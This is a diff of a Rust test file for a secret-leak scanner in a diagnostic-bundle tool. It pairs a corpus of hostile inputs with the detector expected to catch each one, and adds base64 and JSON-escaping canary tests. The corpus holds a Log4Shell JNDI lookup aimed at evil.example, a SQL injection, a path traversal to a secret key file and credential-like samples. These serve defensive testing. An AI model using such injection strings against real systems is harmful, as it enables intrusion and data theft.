@@ -11,6 +11,8 @@ mod common;
 
 use std::net::{Ipv4Addr, Ipv6Addr};
 
+use base64::Engine as _;
+use base64::engine::general_purpose::{STANDARD, URL_SAFE_NO_PAD};
 use candor_log::codes::ConfigClass;
 use candor_support::scan::scan_patterns;
 use candor_support::{BundleBuilder, Canaries, ConfigKey, HitKind, Options, open_bundle};
@@ -56,39 +58,69 @@ fn any_key() -> impl Strategy<Value = ConfigKey> {
     proptest::sample::select(ConfigKey::ALL)
 }
 
-const HOSTILE: &[&str] = &[
-    "",
-    " ",
-    "on\0",
-    "off\n",
-    "\u{202e}txt.exe",
-    "ＴＲＵＥ",
-    "\"}],\"leak\":\"x",
-    "\\u0040",
-    "${jndi:ldap://evil.example/a}",
-    "'; DROP TABLE cases; --",
-    "../../etc/candor/onion/hs_ed25519_secret_key",
-    "reporter@example.org",
-    "203.0.113.7",
-    "2001:db8::7",
-    "::ffff:203.0.113.7",
-    "fe80::1%eth0",
-    "AA:BB:CC:DD:EE:FF",
-    "abcdefghij234567.ONION",
-    "http://abcdefghij234567.onion/upload?token=abc",
-    "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxIn0.sig",
-    "Set-Cookie: session=deadbeef",
+/// Each entry with the detector that must catch it as raw text. `None` marks
+/// text the scan does not flag; the closed schema alone keeps it out.
+const HOSTILE: &[(&str, Option<HitKind>)] = &[
+    ("", None),
+    (" ", None),
+    ("on\0", None),
+    ("off\n", None),
+    ("\u{202e}txt.exe", None),
+    ("ＴＲＵＥ", None),
+    ("\"}],\"leak\":\"x", None),
+    ("\\u0040", None),
+    ("${jndi:ldap://evil.example/a}", None),
+    ("'; DROP TABLE cases; --", None),
+    ("../../etc/candor/onion/hs_ed25519_secret_key", None),
+    ("reporter@example.org", Some(HitKind::Email)),
+    ("203.0.113.7", Some(HitKind::Ipv4)),
+    ("2001:db8::7", Some(HitKind::Ipv6)),
+    ("::ffff:203.0.113.7", Some(HitKind::Ipv4)),
+    ("fe80::1%eth0", Some(HitKind::Ipv6)),
+    ("AA:BB:CC:DD:EE:FF", Some(HitKind::Ipv6)),
+    ("abcdefghij234567.ONION", Some(HitKind::Onion)),
+    ("http://abcdefghij234567.onion_x", Some(HitKind::Onion)),
+    (
+        "http://abcdefghij234567.onion/upload?token=abc",
+        Some(HitKind::Onion),
+    ),
+    (
+        "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxIn0.sig",
+        Some(HitKind::Jwt),
+    ),
+    ("Set-Cookie: session=deadbeef", Some(HitKind::Credential)),
+    ("{\"password\": \"hunter2\"}", Some(HitKind::Credential)),
+    ("{\"token\":\"abcdef0123\"}", Some(HitKind::Credential)),
+    (
+        "{\"session\": \"deadbeefdeadbeef\"}",
+        Some(HitKind::Credential),
+    ),
+    ("{\"cookie\": \"abc\"}", Some(HitKind::Credential)),
+    (
+        "{\\\"passphrase\\\" : \\\"x\\\"}",
+        Some(HitKind::Credential),
+    ),
+    ("__Host-cs=0123456789abcdef", Some(HitKind::Credential)),
+    ("__Host-candor=0123456789abcdef", Some(HitKind::Credential)),
+    ("api_key=abcdef", Some(HitKind::Credential)),
+    ("\"apikey\": \"abcdef\"", Some(HitKind::Credential)),
     // Assembled so that the repository secret scan does not see a key block.
-    concat!("-----BEGIN ", "PRIVATE KEY-----"),
-    "AGE-SECRET-KEY-1QQQQ",
-    "550e8400-e29b-41d4-a716-446655440000",
-    "correct horse battery staple atlas mango river piano cloud ember",
-    "CANARY-7f3a-planted-at-install",
+    (
+        concat!("-----BEGIN ", "PRIVATE KEY-----"),
+        Some(HitKind::PrivateKey),
+    ),
+    ("AGE-SECRET-KEY-1QQQQ", Some(HitKind::PrivateKey)),
+    ("550e8400-e29b-41d4-a716-446655440000", Some(HitKind::Uuid)),
+    (
+        "correct horse battery staple atlas mango river piano cloud ember",
+        None,
+    ),
+    ("CANARY-7f3a-planted-at-install", Some(HitKind::Canary)),
 ];
 
 #[test]
 fn hostile_corpus_never_reaches_the_bundle() {
-    for (i, v) in HOSTILE.iter().enumerate() {
+    for (i, (v, expected)) in HOSTILE.iter().enumerate() {
         let key = ConfigKey::ALL[i % ConfigKey::ALL.len()];
         let text = render(&[(key, v)]);
         let doc: Value = serde_json::from_str(&text).unwrap();
@@ -96,8 +128,26 @@ fn hostile_corpus_never_reaches_the_bundle() {
         if v.trim().len() >= 6 {
             assert!(!text.contains(v), "{v:?}");
         }
-        // And as raw text, the detectors must cope.
-        let _ = canaries().scan(v);
+        // And as raw text, the detectors must give the listed answer.
+        assert_eq!(canaries().scan(v).err(), *expected, "{v:?}");
+    }
+}
+
+/// A canary that is escaped by JSON or re-encoded in base64 is still found.
+#[test]
+fn encoded_canaries_are_found() {
+    let secret = "he said \"plant\" \\here\n?>~";
+    let c = Canaries::new([secret]).unwrap();
+    let escaped = serde_json::to_string(&serde_json::json!({ "k": secret })).unwrap();
+    assert_eq!(c.scan(&escaped), Err(HitKind::Canary), "{escaped}");
+    // Every alignment inside a longer base64 string, both alphabets.
+    for head in ["", "a", "ab", "abc"] {
+        for tail in ["", "x", "xy", "xyz"] {
+            let joined = format!("{head}{secret}{tail}");
+            for enc in [STANDARD.encode(&joined), URL_SAFE_NO_PAD.encode(&joined)] {
+                assert_eq!(c.scan(&enc), Err(HitKind::Canary), "{joined:?}: {enc}");
+            }
+        }
     }
 }
 
@@ -131,6 +181,8 @@ fn detectors_catch_each_kind() {
         "tor.onion_reachable",
         "\"2026-10-01T12:00Z\"",
         "version 1.2.3",
+        "\"key\": \"intake.upload_session_ttl\",",
+        "\"perm.secrets\", \"secret.placement\"",
         "intake.passphrase_multi_report",
         "onion-0123456789abcdef ip-0123456789abcdef",
     ] {
@@ -198,6 +250,19 @@ proptest! {
         prop_assert_eq!(c.scan(&format!("{pre}{shown}{post}")), Err(HitKind::Canary));
         let hex: String = canary.bytes().map(|b| format!("{b:02x}")).collect();
         prop_assert_eq!(c.scan(&format!("{pre}{hex}{post}")), Err(HitKind::Canary));
+    }
+
+    #[test]
+    fn base64_canary_is_found_at_any_offset(
+        head in proptest::collection::vec(any::<u8>(), 0..24),
+        canary in proptest::collection::vec(any::<u8>(), 8..40),
+        tail in proptest::collection::vec(any::<u8>(), 0..24),
+    ) {
+        let c = Canaries::new([&canary]).unwrap();
+        let joined = [head, canary, tail].concat();
+        for enc in [STANDARD.encode(&joined), URL_SAFE_NO_PAD.encode(&joined)] {
+            prop_assert_eq!(c.scan(&enc), Err(HitKind::Canary), "{}", enc);
+        }
     }
 
     #[test]
